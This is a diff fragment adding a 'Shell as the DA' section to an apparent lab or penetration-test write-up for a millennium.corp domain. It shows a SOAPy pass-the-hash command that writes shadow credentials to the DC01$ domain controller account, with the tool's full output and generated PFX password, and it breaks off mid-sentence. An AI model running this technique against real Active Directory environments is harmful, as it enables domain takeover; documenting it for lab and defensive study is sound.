@@ -209,3 +209,27 @@ Certipy v5.1.0 - by Oliver Lyak (ly4k)
 
 I now have the NT hash for this user
 
+# Shell as the DA
+
+```python
+❯❯❯ SOAPy millennium.corp/sully:@dc01.millennium.corp -nt '7824282ac1df535de6726dac2b68556e' --shadow-creds add --shadow-target 'DC01$'
+[*] Searching for target account: DC01$
+[*] Connecting to dc01.millennium.corp for resource:Enumeration
+[+] Target found: CN=DC01,OU=Domain Controllers,DC=MILLENNIUM,DC=CORP
+[*] Generating certificate...
+[+] Certificate generated
+[*] Generating KeyCredential...
+[+] KeyCredential generated with DeviceID: 9170ba20-d42e-9ddd-a11d-50bfc31447f8
+[*] Connecting to dc01.millennium.corp for resource:Enumeration
+[*] Updating msDS-KeyCredentialLink attribute...
+[*] Connecting to dc01.millennium.corp for resource:Resource
+[+] Successfully updated msDS-KeyCredentialLink
+[*] No filename provided, using: K5daz9bQ
+[*] No password provided, using: TeA5SdT3Y1O8hNkornMI
+/home/kali/.local/share/pipx/venvs/soapy/lib/python3.14/site-packages/src/shadow_credentials.py:145: CryptographyDeprecationWarning: Parsed a serial number which wasn't positive (i.e., it was negative or zero), which is disallowed by RFC 5280. Loading this certificate will cause an exception in a future release of cryptography.
+  cert_obj = x509.load_pem_x509_certificate(pem_cert_data, default_backend())
+[+] Saved PFX certificate: K5daz9bQ.pfx
+[+] PFX password: TeA5SdT3Y1O8hNkornMI
+```
+
+Since the 
